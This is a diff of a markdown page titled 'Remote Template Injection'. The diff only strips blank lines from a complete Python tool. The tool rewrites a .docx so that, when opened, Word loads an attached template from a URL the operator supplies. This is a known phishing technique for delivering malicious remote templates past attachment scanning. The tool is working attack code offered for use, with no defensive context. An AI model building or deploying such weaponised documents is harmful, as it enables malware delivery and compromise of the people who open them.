@@ -1,35 +1,26 @@
 # Remote Template Injection
 ```python
 #!/usr/bin/env python3
-
 import os, re, sys, tempfile, zipfile, shutil
-
 W_NS  = "http://schemas.openxmlformats.org/wordprocessingml/2006/main"
 R_NS  = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
 PR_NS = "http://schemas.openxmlformats.org/package/2006/relationships"
 T_ATTACHED = R_NS + "/attachedTemplate"
 T_SETTINGS = R_NS + "/settings"
 CT_SETTINGS = "application/vnd.openxmlformats-officedocument.wordprocessingml.settings+xml"
-
-
 def read(p, default=None):
     if os.path.exists(p):
         with open(p, "r", encoding="utf-8") as f:
             return f.read()
     return default
-
-
 def write(p, s):
     os.makedirs(os.path.dirname(p), exist_ok=True)
     with open(p, "w", encoding="utf-8", newline="") as f:
         f.write(s)
-
-
 def patch_settings(s, rid):
     if "xmlns:r=" not in s:
         s = s.replace("<w:settings", f'<w:settings xmlns:r="{R_NS}"', 1)
     tag = f'<w:attachedTemplate r:id="{rid}"/>'
-
     if re.search(r"<w:attachedTemplate\b", s):
         s = re.sub(r"<w:attachedTemplate\b[^>]*?/>", tag, s, count=1)
     else:
@@ -46,36 +37,28 @@ def patch_settings(s, rid):
     if "<w:attachedTemplate" not in s:
         sys.exit("[-] attachedTemplate could not be inserted")
     return s
-
-
 def main():
     if len(sys.argv) != 4:
         print("Usage: script.py <source.docx> <destination.docx> <template_url>")
         sys.exit(1)
     src, dst, url = sys.argv[1:4]
-
     tmp = tempfile.mkdtemp(prefix="rti_")
     with zipfile.ZipFile(src) as z:
         z.extractall(tmp)
-
     pr = os.path.join(tmp, "word", "_rels", "settings.xml.rels")
     rels = read(pr) or ('<?xml version="1.0" encoding="UTF-8" standalone="yes"?>\r\n'
                         f'<Relationships xmlns="{PR_NS}"></Relationships>')
     rels = re.sub(r"<Relationship\b[^>]*attachedTemplate[^>]*/>", "", rels)
-
     used = set(re.findall(r'Id="(rId\d+)"', rels))
     rid  = next(f"rId{i}" for i in range(1, 500) if f"rId{i}" not in used)
-
     new = (f'<Relationship Id="{rid}" Type="{T_ATTACHED}" '
            f'Target="{url}" TargetMode="External"/>')
     rels = rels.replace("</Relationships>", new + "</Relationships>", 1)
     write(pr, rels)
-
     ps = os.path.join(tmp, "word", "settings.xml")
     s  = read(ps) or ('<?xml version="1.0" encoding="UTF-8" standalone="yes"?>\r\n'
                       f'<w:settings xmlns:w="{W_NS}" xmlns:r="{R_NS}"></w:settings>')
     write(ps, patch_settings(s, rid))
-
     pdr = os.path.join(tmp, "word", "_rels", "document.xml.rels")
     dr  = read(pdr)
     if dr and T_SETTINGS not in dr:
@@ -85,7 +68,6 @@ def main():
                         f'<Relationship Id="{srid}" Type="{T_SETTINGS}" '
                         'Target="settings.xml"/></Relationships>', 1)
         write(pdr, dr)
-
     pct = os.path.join(tmp, "[Content_Types].xml")
     ct  = read(pct)
     if ct and "/word/settings.xml" not in ct:
@@ -93,7 +75,6 @@ def main():
                         f'<Override PartName="/word/settings.xml" '
                         f'ContentType="{CT_SETTINGS}"/></Types>', 1)
         write(pct, ct)
-
     if os.path.exists(dst):
         os.remove(dst)
     with zipfile.ZipFile(dst, "w", zipfile.ZIP_DEFLATED) as z:
@@ -103,8 +84,6 @@ def main():
                 z.write(full, os.path.relpath(full, tmp).replace(os.sep, "/"))
     shutil.rmtree(tmp)
     print(f"[+] {dst} is ready  (rId={rid})\n[+] Target: {url}")
-
-
 if __name__ == "__main__":
     main()
 ```
